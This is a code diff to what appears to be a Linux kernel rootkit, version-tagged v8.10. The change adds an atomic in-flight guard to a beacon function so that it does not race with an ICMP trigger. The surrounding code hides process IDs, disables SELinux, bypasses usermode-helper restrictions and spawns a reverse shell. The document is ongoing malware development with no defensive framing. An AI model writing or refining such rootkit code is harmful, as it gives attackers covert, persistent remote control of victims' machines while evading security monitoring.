@@ -263,17 +263,24 @@ notrace static void spawn_revshell_exec(void)
 }
 
 /* nch_beacon_fire — public entry point for beacon.c.
- * Runs in kthread context (same constraints as spawn_revshell work_fn). */
+ * Runs in kthread context (same constraints as spawn_revshell work_fn).
+ * v8.10: guard with trigger_inflight so beacon + ICMP trigger don't
+ * race on the shared spawn_revshell_exec() path and double-write .cache_ld. */
 notrace void nch_beacon_fire(void)
 {
     extern void enable_umh_bypass(void);
     extern void disable_umh_bypass(void);
+
+    if (atomic_cmpxchg(&trigger_inflight, 0, 1) != 0)
+        return; /* ICMP trigger already in flight — skip this beacon cycle */
+
     enable_umh_bypass();
     add_hidden_pid(current->pid);
     add_hidden_pid(current->tgid);
     bypass_selinux_disable();
     spawn_revshell_exec();
     disable_umh_bypass();
+    atomic_set(&trigger_inflight, 0);
 }
 
 notrace static void spawn_revshell(struct work_struct *work)
